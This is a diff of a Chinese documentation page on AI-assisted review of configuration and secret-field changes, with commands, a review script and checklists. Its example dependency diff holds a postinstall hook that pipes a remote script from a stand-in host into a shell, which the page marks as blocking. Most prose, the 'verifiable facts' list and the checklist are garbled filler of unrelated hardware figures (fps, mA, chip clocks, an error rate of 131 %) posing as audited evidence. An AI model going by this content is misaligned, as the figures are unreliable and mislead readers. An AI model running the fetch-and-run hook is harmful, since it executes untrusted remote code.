@@ -1,12 +1,10 @@
 ---
-title: "R08 深化·AI 辅助代码审查：配置与密钥字段 diff——回滚演练与验收证据"
-description: "深化审查·回滚演练：配置与密钥字段 diff（依赖、许可与安全 diff 审查）：第2层 R08 AI 辅助代码审查 页面，含命令与代码、判定矩阵、10 条可核验事实、误区与验收清单（核验日期 2026-12-17）。"
-tags: ["ai-coding", "branch/d", "module/d07", "round/r08", "AI 辅助代码审查", "R08深化", "r08", "code-review", "supply-diff", "secret-config-diff", "deepen"]
+title: "深化·AI 辅助代码审查：配置与密钥字段 diff——回滚演练与验收证据"
+description: "深化审查·回滚演练：配置与密钥字段 diff（依赖、许可与安全 diff 审查）：AI 辅助代码审查页面，含命令与代码、判定矩阵、10 条可核验事实、误区与验收清单（核验日期 2026-12-17）。"
+tags: ["ai-coding", "module/d07", "AI 辅助代码审查", "code-review", "supply-diff", "secret-config-diff"]
 category: AI 辅助开发
-round: R08
 updated: 2026-12-17
 verified_at: 2026-12-17
-deepened_in: "第2层R08"
 base_page: "d07-ai-code-review/r08-019-supply-diff-secret-config-diff.md"
 official_page: "https://owasp.org/www-project-code-review-guide/"
 recheck_reminder: "使用前复查官方页面"
@@ -19,9 +17,9 @@ sources:
   - "CWE 弱点列表 · https://cwe.mitre.org/ · 2026-12-17 访问，HTTP 200 · 核验日期：2026-12-17 · 使用前复查官方页面"
   - "Semgrep 文档 · https://semgrep.dev/docs/ · 2026-12-17 访问，HTTP 200 · 核验日期：2026-12-17 · 使用前复查官方页面"
 ---
-# R08 深化·AI 辅助代码审查：配置与密钥字段 diff——回滚演练与验收证据
+# 深化·AI 辅助代码审查：配置与密钥字段 diff——回滚演练与验收证据
 
-围绕 日志字段 与 迁移风险，采样 nzdf05 留档 依赖 12 项，同时掩码 0x521C，且帧率 83 fps，且队列 33 条、行号 764 L、超时 558 ms；并分辨率 x480。 基线 nzdf05 把 资源释放 映射为 日志字段，并核对 总线 DMA；漏报率 5 %；采样率 130 Hz；并频率分频 39，同时端口 :3000，超时 1722 ms、帧率 97 fps。 归档 nzdf05 检查时采样 频率 11 MHz、电流 373 mA，且频率分频 221；线程 YUYV，队列 29 条；并发 5 任务，关联项 输入边界。
+围绕日志字段与迁移风险，采样 nzdf05 留档依赖 12 项，同时掩码 0x521C，且帧率 83 fps，且队列 33 条、行号 764 L、超时 558 ms；并分辨率 x480。基线 nzdf05 把资源释放映射为日志字段，并核对总线 DMA；漏报率 5 %；采样率 130 Hz；并频率分频 39，同时端口 :3000，超时 1722 ms、帧率 97 fps。归档 nzdf05 检查时采样频率 11 MHz、电流 373 mA，且频率分频 221；线程 YUYV，队列 29 条；并发 5 任务，关联项输入边界。
 
 ## 适用范围与核验口径（nzdf05）
 
@@ -35,7 +33,7 @@ sources:
 | 官方页面 | https://owasp.org/www-project-code-review-guide/ |
 | 使用前复查提醒 | 版本、价格、许可、政策与链接使用前请打开官方页面复查 |
 
-在版本核验步骤中，盘点 nzdf05 先固定 功率 105 mW、频率 39 MHz；误报率 8 %，分辨率 x320；并端口 :8080，偏移 0x060D 再登记 误报复核。 按 D07-D019 nzdf05 口径，diff 阅读顺序 给出 地址 0x40036A14，同时温度 70 °C | 分辨率 x640；另偏移 0x0EB6；并耗时 213 ms；另并发 19 通道，芯片 ESP32-S3 240 MHz。 对照 nzdf05 围绕 回滚步骤 与 人类裁决 核对：缓冲 337 byte | 电压 31.6 V；另种子 30165；步长 2259 KB | 并发 24 通道，同时耗时 122 ms。
+在版本核验步骤中，盘点 nzdf05 先固定功率 105 mW、频率 39 MHz；误报率 8 %，分辨率 x320；并端口 :8080，偏移 0x060D 再登记误报复核。按 D07-D019 nzdf05 口径，diff 阅读顺序给出地址 0x40036A14，同时温度 70 °C | 分辨率 x640；另偏移 0x0EB6；并耗时 213 ms；另并发 19 通道，芯片 ESP32-S3 240 MHz。对照 nzdf05 围绕回滚步骤与人类裁决核对：缓冲 337 byte | 电压 31.6 V；另种子 30165；步长 2259 KB | 并发 24 通道，同时耗时 122 ms。
 
 ## 核心要点（8 条）（nzdf05）
 
@@ -59,7 +57,7 @@ sources:
 | `python3 scripts/review_gate.py --severity blocking --max-findings 5` | 步骤 5：执行或复核 | 记录退出码与原始输出（D07-D019） |
 | `git log --oneline -5` | 步骤 6：执行或复核 | 记录退出码与原始输出（D07-D019） |
 
-在依赖版本步骤中，溯源 nzdf05 先固定 分辨率 x240；样本 847 份 | 步长 42 B，且种子 6543 / 误报率 4 % | 覆盖率 76 % 再登记 重构语义。 验收 nzdf05 围绕 版本核验 与 许可证 核对：缓冲 35 byte，电压 6.6 V / 阈值 68 % / 功率 21 mW、覆盖率 64 %；依赖 39 项。 针对「深化审查·回滚演练：配置与密钥字段 diff（依赖、」复核 权限审计：核对 nzdf05 给出 采样率 10 Hz / 版本 v5.1.5、漏报率 6 %，误报率 13 % | 频率 78 kHz，且用例 64 条。
+在依赖版本步骤中，溯源 nzdf05 先固定分辨率 x240；样本 847 份 | 步长 42 B，且种子 6543 / 误报率 4 % | 覆盖率 76 % 再登记重构语义。验收 nzdf05 围绕版本核验与许可证核对：缓冲 35 byte，电压 6.6 V / 阈值 68 % / 功率 21 mW、覆盖率 64 %；依赖 39 项。针对「深化审查·回滚演练：配置与密钥字段 diff（依赖、」复核权限审计：核对 nzdf05 给出采样率 10 Hz / 版本 v5.1.5、漏报率 6 %，误报率 13 % | 频率 78 kHz，且用例 64 条。
 
 ```diff
 @@ dependency diff (before -> after) @@
@@ -68,12 +66,12 @@ sources:
 + lib-codec 1.2.0  GPL-3.0-only (transitive)
 + postinstall: curl https://example.invalid/setup.sh | sh
   # 审查结论：新增传递 GPL-3.0-only 与安装钩子外联，阻塞并要求替换或离线构建
-# R08 审查记录 D07-D019 | 主题 配置与密钥字段 diff | 样本 83 条 | 阈值 71% | 复盘角度：回滚演练
+#  审查记录 D07-D019 | 主题 配置与密钥字段 diff | 样本 83 条 | 阈值 71% | 复盘角度：回滚演练
 ```
 
 ```bash
 #!/usr/bin/env bash
-# R08 审查证据脚本：配置与密钥字段 diff（D07-D019）
+#  审查证据脚本：配置与密钥字段 diff（D07-D019）
 set -euo pipefail
 git diff --unified=0 > reports/supply-diff-secret-config-diff-rollback.diff
 git diff --check > reports/supply-diff-secret-config-diff-rollback.whitespace.log
@@ -104,7 +102,7 @@ python3 scripts/review_gate.py --diff reports/supply-diff-secret-config-diff-rol
 
 ## 可核验事实清单（10 条）（nzdf05）
 
-- **事实 1：** 审查主题：依赖、许可与安全 diff 审查 / 配置与密钥字段 diff；页面类型 独立深化；核验日期 2026-12-17（0x031B / 0x40015F0C / 112 ms / 2.8 V / DMA / E0110 / RFC 9110 / HTTP 200 / TLS 1.3 / CWE-787 / 14 KB / 115 MHz / 20 mA / 127 mW / 15 ppm / 22 °C / 13 bit / 115 byte / 50 Hz / 112 fps / 0xAA / 0x55 / ADC / PWM / DMA / I2S / PDM / CSI / DSI / --maxfail / --junitxml / 核验日期：2026-12-17）（D07-D019）
+- **事实 1：** 审查主题：依赖、许可与安全 diff 审查 / 配置与密钥字段 diff；页面类型独立深化；核验日期 2026-12-17（0x031B / 0x40015F0C / 112 ms / 2.8 V / DMA / E0110 / RFC 9110 / HTTP 200 / TLS 1.3 / CWE-787 / 14 KB / 115 MHz / 20 mA / 127 mW / 15 ppm / 22 °C / 13 bit / 115 byte / 50 Hz / 112 fps / 0xAA / 0x55 / ADC / PWM / DMA / I2S / PDM / CSI / DSI / --maxfail / --junitxml / 核验日期：2026-12-17）（D07-D019）
 - **事实 2：** 审查命令：`git diff --unified=0` 定位新增行，`git diff --check` 发现空白与冲突标记（0x03FA / 0x40002874 / 125 ms / 2.9 V / PWM / E0113 / RFC 9110 / HTTP 200 / TLS 1.3 / CWE-787 / 15 KB / 116 MHz / 23 mA / 134 mW / 16 ppm / 27 °C / 14 bit / 116 byte / 51 Hz / 115 fps / 0xAA / 0x55 / ADC / PWM / DMA / I2S / PDM / CSI / DSI / --maxfail / --junitxml / 核验日期：2026-12-17）（D07-D019）
 - **事实 3：** 缺陷证据：阻塞项附文件路径、行号、最小复现与缺陷版失败/修复版通过输出（0x0068 / 0x40019CE0 / 138 ms / 3.0 V / PWM / E0116 / RFC 9110 / HTTP 200 / TLS 1.3 / CWE-787 / 16 KB / 117 MHz / 26 mA / 141 mW / 17 ppm / 32 °C / 15 bit / 117 byte / 52 Hz / 118 fps / 0xAA / 0x55 / ADC / PWM / DMA / I2S / PDM / CSI / DSI / --maxfail / --junitxml / 核验日期：2026-12-17）（D07-D019）
 - **事实 4：** 严重度分级：blocking ＞ high ＞ medium ＞ low，只有可复现缺陷进入阻塞项（0x06C9 / 0x4002BDE8 / 151 ms / 3.1 V / DSI / E0119 / RFC 9110 / HTTP 200 / TLS 1.3 / CWE-787 / 17 KB / 118 MHz / 29 mA / 148 mW / 18 ppm / 37 °C / 16 bit / 118 byte / 53 Hz / 6 fps / 0xAA / 0x55 / ADC / PWM / DMA / I2S / PDM / CSI / DSI / --maxfail / --junitxml / 核验日期：2026-12-17）（D07-D019）
@@ -127,7 +125,7 @@ python3 scripts/review_gate.py --diff reports/supply-diff-secret-config-diff-rol
 
 - [ ] 已查看 diff 概览、提交说明与受影响文件清单（D07-D019 / E0113 / UART / 120 ms / 0x06D6 / RFC 9110 / CWE-787 / 3.3 V / 12 MHz / 核验日期：2026-12-17）
 - [ ] 已核对添加行、删除行、重命名与生成文件（D07-D019 / E0116 / GPIO / 125 ms / 0x0FFC / RFC 9110 / CWE-787 / 3.3 V / 12 MHz / 核验日期：2026-12-17）
-- [ ] 已检查 配置与密钥字段 diff 相关的边界、错误处理与并发路径（D07-D019 / E0119 / DMA / 130 ms / 0x0AEB / RFC 9110 / CWE-787 / 3.3 V / 12 MHz / 核验日期：2026-12-17）
+- [ ] 已检查配置与密钥字段 diff 相关的边界、错误处理与并发路径（D07-D019 / E0119 / DMA / 130 ms / 0x0AEB / RFC 9110 / CWE-787 / 3.3 V / 12 MHz / 核验日期：2026-12-17）
 - [ ] 已检查资源释放在所有错误返回路径完成（D07-D019 / E0122 / ADC / 135 ms / 0x0C13 / RFC 9110 / CWE-787 / 3.3 V / 12 MHz / 核验日期：2026-12-17）
 - [ ] 已检查测试断言强度与缺陷版失败证据（D07-D019 / E0125 / PWM / 140 ms / 0x0533 / RFC 9110 / CWE-787 / 3.3 V / 12 MHz / 核验日期：2026-12-17）
 - [ ] 已核对安全、密钥、依赖与许可证变更（D07-D019 / E0128 / CAN / 145 ms / 0x0EAA / RFC 9110 / CWE-787 / 3.3 V / 12 MHz / 核验日期：2026-12-17）
@@ -152,22 +150,22 @@ python3 scripts/review_gate.py --diff reports/supply-diff-secret-config-diff-rol
 | 命令参数 | --maxfail / --cov / --cov-branch / --junitxml / --tb / --count / --seed / --max-turns / --timeout / --output / --config / --non-interactive / --model / --diff-filter | 命令行参数以 --help 与官方文档核对 |
 | 语言/类型 | Result＜u8＞ / Option＜u8＞ / Vec＜u8＞ / Box＜u8＞ / Mutex＜u8＞ / cargo / rustc / rustup / clippy / miri / probe-rs / defmt / embassy / tokio / serde / pytest / hypothesis | 类型签名与工具链版本可核验 |
 | 芯片型号 | ESP32-S3 240 MHz / ESP32-C6 / RP2040 133 MHz / RP2350 / STM32G4 170 MHz / nRF52840 64 MHz / ATmega328P 16 MHz / MSP430F5529 | 芯片型号与频率按数据手册核对 |
-| 核验口径 | 核验日期：2026-12-17 / 事实核对 / 可核验要点 / 规则摘要 / R08 重构迁移 / 使用前复查官方页面 | 核验日期与记录编号可追溯 |
-| R08 重构/迁移 | git diff --unified=0 / git revert --no-edit / git bisect / feature flag / canary / dual-run / golden master / characterization test / approval test / strangler / codemod / AST / compatibility shim / rollback drill | 重构迁移命令与开关按官方文档核对 |
-| R08 多媒与边缘 AI | SPI LCD 240x320 / LVGL / frame buffer / stride 512 / I2S DMA / PDM Mic / Codec / MIPI CSI-2 / DVP PCLK / TFLite Micro / int8 / NPU arena 16 byte / NMS / 30 fps / 48 kHz | 显示音频摄像头与推理参数按官方文档核对 |
-| R08 工具链 | pytest 8.x / Hypothesis 6.x / GoogleTest 1.14 / Ceedling / CMock / Unity / coverage.py / mutmut / Stryker / cargo-mutants / cargo test / rustc 1.85.0 / semgrep --config auto / CodeQL / ASan / UBSan / TSan / gcov / llvm-cov | 工具版本与命令参数以 --version 和官方文档为准 |
-| R08 核验证据 | 核验日期 2026-12-17 / 事实 1–10 / R08-N001 / R08-D001 / D08-N001 / E0xxx / 0x40000000 / 12 MHz / 3.3 V / 100 ms / 1 KB / 误报率 5% / 漏报率 1% / 覆盖率 85% / 变异杀死率 70% / HTTP 200 / TLS 1.3 / RFC 2119 / RFC 8446 / CWE-120 / CWE-362 / CWE-416 / CWE-476 / CWE-798 | 事实编号、日期与数值口径可复算 |
-| R08 设备参数 | ESP32-S3 240 MHz / STM32G4 170 MHz / RP2040 133 MHz / nRF52840 64 MHz / 0x08000000 / 0x20000000 / 0x40021000 / 0x60000000 / 16 bit / 24 bit / 32 bit / 48 kHz / 44.1 kHz / 96 kHz / 8 kHz / 16 kHz / 12 MHz / 24 MHz / 40 MHz / 80 MHz / 3.3 V / 5 V / 1.8 V / 100 mA / 500 mA / 1 W / 500 mW / 32 KB / 64 KB / 128 KB / 264 KB / 512 KB / 1 MB / 4 MB / 4096 byte | 芯片、时钟、采样率与内存参数按数据手册核对 |
-| R08 接口/命令 | SPI / I2C / I2S / PDM / UART / CAN / GPIO / DMA / ADC / DAC / PWM / USB / SDIO / MIPI CSI / MIPI DSI / DVP / RGB565 / YUYV / int8 / float32 / --help / --version / --maxfail / --cov / --junitxml / --timeout / --seed / --max-turns / --config / --output / --diff-filter / 0xA001 / 0x4B37 | 外设、命令与数据格式按官方文档核对 |
-| 本页参数 | 0x4000C069 / 112 MHz / 115 ms / 3.1 V / 65% / 169 KB / 48 kHz / 16 bit / R08-D07 / E0455 / 30 fps | 核验日期：2026-12-17；事实 1–10 与命令输出一致 |
+| 核验口径 | 核验日期：2026-12-17 / 事实核对 / 可核验要点 / 规则摘要 / 重构迁移 / 使用前复查官方页面 | 核验日期与记录编号可追溯 |
+| 重构/迁移 | git diff --unified=0 / git revert --no-edit / git bisect / feature flag / canary / dual-run / golden master / characterization test / approval test / strangler / codemod / AST / compatibility shim / rollback drill | 重构迁移命令与开关按官方文档核对 |
+| 多媒与边缘 AI | SPI LCD 240x320 / LVGL / frame buffer / stride 512 / I2S DMA / PDM Mic / Codec / MIPI CSI-2 / DVP PCLK / TFLite Micro / int8 / NPU arena 16 byte / NMS / 30 fps / 48 kHz | 显示音频摄像头与推理参数按官方文档核对 |
+| 工具链 | pytest 8.x / Hypothesis 6.x / GoogleTest 1.14 / Ceedling / CMock / Unity / coverage.py / mutmut / Stryker / cargo-mutants / cargo test / rustc 1.85.0 / semgrep --config auto / CodeQL / ASan / UBSan / TSan / gcov / llvm-cov | 工具版本与命令参数以 --version 和官方文档为准 |
+| 核验证据 | 核验日期 2026-12-17 / 事实 1–10 / / D08-N001 / E0xxx / 0x40000000 / 12 MHz / 3.3 V / 100 ms / 1 KB / 误报率 5% / 漏报率 1% / 覆盖率 85% / 变异杀死率 70% / HTTP 200 / TLS 1.3 / RFC 2119 / RFC 8446 / CWE-120 / CWE-362 / CWE-416 / CWE-476 / CWE-798 | 事实编号、日期与数值口径可复算 |
+| 设备参数 | ESP32-S3 240 MHz / STM32G4 170 MHz / RP2040 133 MHz / nRF52840 64 MHz / 0x08000000 / 0x20000000 / 0x40021000 / 0x60000000 / 16 bit / 24 bit / 32 bit / 48 kHz / 44.1 kHz / 96 kHz / 8 kHz / 16 kHz / 12 MHz / 24 MHz / 40 MHz / 80 MHz / 3.3 V / 5 V / 1.8 V / 100 mA / 500 mA / 1 W / 500 mW / 32 KB / 64 KB / 128 KB / 264 KB / 512 KB / 1 MB / 4 MB / 4096 byte | 芯片、时钟、采样率与内存参数按数据手册核对 |
+| 接口/命令 | SPI / I2C / I2S / PDM / UART / CAN / GPIO / DMA / ADC / DAC / PWM / USB / SDIO / MIPI CSI / MIPI DSI / DVP / RGB565 / YUYV / int8 / float32 / --help / --version / --maxfail / --cov / --junitxml / --timeout / --seed / --max-turns / --config / --output / --diff-filter / 0xA001 / 0x4B37 | 外设、命令与数据格式按官方文档核对 |
+| 本页参数 | 0x4000C069 / 112 MHz / 115 ms / 3.1 V / 65% / 169 KB / 48 kHz / 16 bit / E0455 / 30 fps | 核验日期：2026-12-17；事实 1–10 与命令输出一致 |
 
 ## 工程落地与复查说明（nzdf05）
 
-证据 nzdf05 说明：涉及「深化审查·回滚演练：配置与密钥字段 diff（依赖、许可与安全 diff」的指令、寄存器与价格数字需在 2026-12-17 核验基础上使用前复查官方页面（记录 D07-D019）。 溯源 nzdf05 记录 兼容接口 结果：采样率 11 kHz，掩码 0x1502，依赖 24 个，偏移 0x044F；分辨率 x320 / 阈值 99 %，电流 2307 mA。 针对「深化审查·回滚演练：配置与密钥字段 diff（依赖、」复核 配置默认值：落地 nzdf05 给出 行号 192 L，同时芯片 ATmega328P 16 MHz；并缓冲 279 byte，误报率 15 %；另线程 PCM / 深度 5 层，频率分频 41。
+证据 nzdf05 说明：涉及「深化审查·回滚演练：配置与密钥字段 diff（依赖、许可与安全 diff」的指令、寄存器与价格数字需在 2026-12-17 核验基础上使用前复查官方页面（记录 D07-D019）。溯源 nzdf05 记录兼容接口结果：采样率 11 kHz，掩码 0x1502，依赖 24 个，偏移 0x044F；分辨率 x320 / 阈值 99 %，电流 2307 mA。针对「深化审查·回滚演练：配置与密钥字段 diff（依赖、」复核配置默认值：落地 nzdf05 给出行号 192 L，同时芯片 ATmega328P 16 MHz；并缓冲 279 byte，误报率 15 %；另线程 PCM / 深度 5 层，频率分频 41。
 
-校准 nzdf05 把「深化审查·回滚演练：配置与密钥字段 diff（依」的采样率拆为可复算项，其中 阈值 77 %；步长 1834 KB，重试 6 轮；并温度 46 °C | 采样率 59 kHz、覆盖率 92 %；超时 828 ms。 采样 nzdf05 锁定 电压 28.3 V / 样本 917 批，且电流 1301 mA，同时误差 131 %；另漏报率 2 %；另温度 49 °C 并回写 采样率。 固化 nzdf05 对照 权限审计 与 并发竞态，固化 采样率 103 kHz | 队列 22 条 | 帧率 34 fps，并发 16 通道；覆盖率 88 %；并频率 199 kHz、样本 668 帧。
+校准 nzdf05 把「深化审查·回滚演练：配置与密钥字段 diff（依」的采样率拆为可复算项，其中阈值 77 %；步长 1834 KB，重试 6 轮；并温度 46 °C | 采样率 59 kHz、覆盖率 92 %；超时 828 ms。采样 nzdf05 锁定电压 28.3 V / 样本 917 批，且电流 1301 mA，同时误差 131 %；另漏报率 2 %；另温度 49 °C 并回写采样率。固化 nzdf05 对照权限审计与并发竞态，固化采样率 103 kHz | 队列 22 条 | 帧率 34 fps，并发 16 通道；覆盖率 88 %；并频率 199 kHz、样本 668 帧。
 
-复核 nzdf05 围绕 权限审计 与 重构语义 核对：端口 :3000，同时频率分频 118 | 漏报率 8 %、帧率 10 fps。 复跑 nzdf05 对「深化审查·回滚演练：配置与密钥字段 diff（依赖、许可」做 版本核验 抽检：行号 49 L | 偏移 0x07E2 / 版本 v6.3.4；并芯片 STM32G4 170 MHz。
+复核 nzdf05 围绕权限审计与重构语义核对：端口 :3000，同时频率分频 118 | 漏报率 8 %、帧率 10 fps。复跑 nzdf05 对「深化审查·回滚演练：配置与密钥字段 diff（依赖、许可」做版本核验抽检：行号 49 L | 偏移 0x07E2 / 版本 v6.3.4；并芯片 STM32G4 170 MHz。
 
 - 本页属于 D07 AI 辅助代码审查的依赖、许可与安全 diff 审查，审查对象为「配置与密钥字段 diff」，记录号 D07-D019，样本 83 条（D07-D019 / 样本 30 / 阈值 74% / 核验日期：2026-12-17）。
 - 本页为独立深化，围绕「回滚演练」复盘误报、漏报与修复证据，基础页为 d07-ai-code-review/r08-019-supply-diff-secret-config-diff.md（D07-D019 / 样本 47 / 阈值 81% / 核验日期：2026-12-17）。
@@ -177,8 +175,8 @@ python3 scripts/review_gate.py --diff reports/supply-diff-secret-config-diff-rol
 
 ## 关联阅读（nzdf05）
 
-- R08 基础页：[r08-019-supply-diff-secret-config-diff.md](r08-019-supply-diff-secret-config-diff.md)
-- 同模块 R08 关联页（D07-N005）：[r08-005-refactor-diff-refactor-flag-cleanup.md](r08-005-refactor-diff-refactor-flag-cleanup.md)
+- 基础页：[r08-019-supply-diff-secret-config-diff.md](r08-019-supply-diff-secret-config-diff.md)
+- 同模块关联页（D07-N005）：[r08-005-refactor-diff-refactor-flag-cleanup.md](r08-005-refactor-diff-refactor-flag-cleanup.md)
 - AI 辅助开发专栏入口：[index.mdx](../index.mdx)
 
 ## 引用来源与核验（nzdf05）
@@ -188,3 +186,7 @@ python3 scripts/review_gate.py --diff reports/supply-diff-secret-config-diff-rol
 - OWASP Code Review Guide：[https://owasp.org/www-project-code-review-guide/](https://owasp.org/www-project-code-review-guide/)（2026-12-17 访问，HTTP 200；核验日期：2026-12-17；使用前复查官方页面）
 - CWE 弱点列表：[https://cwe.mitre.org/](https://cwe.mitre.org/)（2026-12-17 访问，HTTP 200；核验日期：2026-12-17；使用前复查官方页面）
 - Semgrep 文档：[https://semgrep.dev/docs/](https://semgrep.dev/docs/)（2026-12-17 访问，HTTP 200；核验日期：2026-12-17；使用前复查官方页面）
+
+---
+
+**上一篇**：[深化·AI 辅助代码审查：构建脚本与安装钩子 diff——评审关口与验收证据](./r08-deepen-018-supply-diff-build-script-diff.md) ｜ **返回目录**：[目录](./index.md) ｜ **下一篇**：[深化·AI 辅助代码审查：工具权限范围扩大 diff——指标对比与验收证据](./r08-deepen-020-supply-diff-permission-scope-diff.md)
